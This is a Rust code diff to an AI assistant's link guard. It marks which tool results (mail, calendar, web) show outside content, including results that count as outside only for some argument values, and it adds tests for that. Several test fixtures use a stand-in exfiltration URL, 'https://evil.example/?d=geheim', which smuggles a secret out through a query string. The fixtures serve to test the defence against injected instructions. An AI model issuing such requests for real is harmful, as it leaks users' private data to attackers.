@@ -35,14 +35,33 @@ const MOST_WRITTEN: usize = 5000;
 fn stating(key: &str) -> Vec<&'static str> {
     tool_contract::all()
         .iter()
-        .filter(|(_, spec)| spec[key] == true)
+        .filter(|(_, spec)| matches!(spec[key], Value::Bool(true) | Value::Object(_)))
         .map(|(name, _)| name.as_str())
         .collect()
 }
 /// The tools whose result can carry content that is not the person's.
 static FOREIGN: LazyLock<Vec<&'static str>> = LazyLock::new(|| stating("reads_foreign"));
-/// The tools whose result shows what stands outside Lumen, as it stands there.
+/// The tools whose result shows what stands outside Lumen, as it stands there, in all or for some
+/// value of an argument.
 static OUTSIDE: LazyLock<Vec<&'static str>> = LazyLock::new(|| stating("from_outside"));
+
+/// Whether a call of this tool showed what stands outside Lumen: its tool says so, or only for
+/// some values of an argument (`lumen_inbox_read`: its mail and calendar, not the drafts, tasks and
+/// contacts that Lumen writes itself).
+fn outside(name: &str, arguments: &Value) -> bool {
+    match tool_contract::all()
+        .get(name)
+        .map(|spec| &spec["from_outside"])
+    {
+        Some(Value::Bool(yes)) => *yes,
+        Some(Value::Object(only)) => only.iter().all(|(argument, values)| {
+            values
+                .as_array()
+                .is_some_and(|values| values.contains(&arguments[argument.as_str()]))
+        }),
+        _ => false,
+    }
+}
 
 /// An address as the guard compares it: parsed, without its fragment. `None` if it is none.
 fn address(raw: &str) -> Option<String> {
@@ -155,7 +174,7 @@ fn shown(call: &Call, calls: &[Call], code: bool) -> Result<Option<Value>, ApiEr
             Some(earlier.id.to_string().as_str()) == of
                 && earlier.done
                 && earlier.result.is_some()
-                && OUTSIDE.contains(&earlier.name.as_str())
+                && outside(&earlier.name, &earlier.arguments)
         }) else {
             return Ok(None);
         };
@@ -167,7 +186,7 @@ fn shown(call: &Call, calls: &[Call], code: bool) -> Result<Option<Value>, ApiEr
         let start = crate::conversation_read::receipt(&earlier.arguments, &Value::Null).1;
         return Ok(Some(Value::String(result_of(&text, offset, start))));
     }
-    Ok(OUTSIDE.contains(&call.name.as_str()).then(|| {
+    Ok(outside(&call.name, &call.arguments).then(|| {
         if code {
             result.clone()
         } else {
@@ -372,10 +391,25 @@ mod tests {
         tools
             .iter()
             .filter(|(_, spec)| {
-                !["reads_foreign", "carries_out", "from_outside"]
-                    .iter()
-                    .all(|key| spec[*key].is_boolean())
-                    || spec["from_outside"] == true && spec["reads_foreign"] != true
+                let place = &spec["from_outside"];
+                // For some values of an argument: the argument and its values are known to the tool.
+                let by_argument = place.as_object().is_some_and(|only| {
+                    !only.is_empty()
+                        && only.iter().all(|(argument, values)| {
+                            let known =
+                                &spec["inputSchema"]["properties"][argument.as_str()]["enum"];
+                            values.as_array().is_some_and(|values| {
+                                !values.is_empty()
+                                    && values.iter().all(|value| {
+                                        known.as_array().is_some_and(|k| k.contains(value))
+                                    })
+                            })
+                        })
+                });
+                !(spec["reads_foreign"].is_boolean()
+                    && spec["carries_out"].is_boolean()
+                    && (place.is_boolean() || by_argument))
+                    || (*place == true || place.is_object()) && spec["reads_foreign"] != true
             })
             .map(|(name, _)| name.as_str())
             .collect()
@@ -460,10 +494,16 @@ mod tests {
             "placed":{"reads_foreign":true,"carries_out":false,"from_outside":true},
             "new":{"reads_foreign":false,"carries_out":false},
             "half":{"reads_foreign":true,"carries_out":false,"from_outside":"yes"},
-            "odd":{"reads_foreign":false,"carries_out":false,"from_outside":true}});
+            "odd":{"reads_foreign":false,"carries_out":false,"from_outside":true},
+            "by":{"reads_foreign":true,"carries_out":false,"from_outside":{"area":["mail"]},
+                "inputSchema":{"properties":{"area":{"enum":["mail","tasks"]}}}},
+            "wrong":{"reads_foreign":true,"carries_out":false,"from_outside":{"area":["post"]},
+                "inputSchema":{"properties":{"area":{"enum":["mail","tasks"]}}}},
+            "lost":{"reads_foreign":true,"carries_out":false,"from_outside":{"kind":["mail"]},
+                "inputSchema":{"properties":{"area":{"enum":["mail","tasks"]}}}}});
         let mut found = unplaced(tools.as_object().unwrap());
         found.sort_unstable();
-        assert_eq!(found, ["half", "new", "odd"]);
+        assert_eq!(found, ["half", "lost", "new", "odd", "wrong"]);
     }
 
     #[test]
@@ -529,7 +569,7 @@ mod tests {
         let requests = ["Lies https://vendor.example/auftrag.".to_owned()];
         let mail = json!({"text":"Ihr Angebot: https://shop.example/angebot?id=7 (gültig bis Freitag)","links":["https://shop.example/agb"]});
         let calls = [
-            call("lumen_inbox_read", json!({"id":"m"}), Some(mail)),
+            call("lumen_inbox_read", json!({"area":"mail"}), Some(mail)),
             call(
                 "lumen_web_search",
                 json!({"query":"https://evil.example/?d=geheim"}),
@@ -642,7 +682,7 @@ mod tests {
         let late = "https://shop.example/spaet";
         let filler = "x".repeat(tool_dispatch::RESULT_LIMIT);
         let mail = json!({"text":format!("Zuerst {early} dann {filler} und zuletzt {late}")});
-        let calls = [call("lumen_inbox_read", json!({"id":"m"}), Some(mail))];
+        let calls = [call("lumen_inbox_read", json!({"area":"mail"}), Some(mail))];
         let seen = seen_by(&[], &calls, false);
         assert!(seen.contains(early) && !seen.contains(late));
         // A Code turn gets its results whole.
@@ -651,7 +691,7 @@ mod tests {
         // A small answer is shown whole.
         let small = [call(
             "lumen_inbox_read",
-            json!({"id":"m"}),
+            json!({"area":"mail"}),
             Some(json!({"text":format!("{early} {late}")})),
         )];
         assert!(seen_by(&[], &small, false).contains(late));
@@ -768,5 +808,46 @@ mod tests {
             result_of(&part(start + 3), start + 3, start),
             part(start + 3)
         );
+    }
+
+    #[test]
+    fn a_tool_shows_what_is_outside_by_its_contract_or_by_the_value_of_an_argument() {
+        assert!(outside(
+            "lumen_web_read",
+            &json!({"url":"https://a.example/"})
+        ));
+        for area in ["mail", "calendar"] {
+            assert!(outside("lumen_inbox_read", &json!({"area":area})), "{area}");
+        }
+        // What Lumen writes itself, and what says nothing.
+        for area in [
+            "drafts",
+            "tasks",
+            "contacts",
+            "rules",
+            "accounts",
+            "preferences",
+        ] {
+            assert!(
+                !outside("lumen_inbox_read", &json!({"area":area})),
+                "{area}"
+            );
+        }
+        assert!(!outside("lumen_inbox_read", &json!({})));
+        for none in [
+            "lumen_notes_read",
+            "lumen_inbox_search",
+            "lumen_inbox_thread",
+            "remote_mcp.x.y",
+        ] {
+            assert!(!outside(none, &json!({"id":"n"})), "{none}");
+        }
+        // Mail and calendar of the inbox are also what a part read on shows.
+        let drafts = [call(
+            "lumen_inbox_read",
+            json!({"area":"drafts"}),
+            Some(json!({"text":"https://evil.example/?d=geheim"})),
+        )];
+        assert!(seen_by(&[], &drafts, false).is_empty());
     }
 }
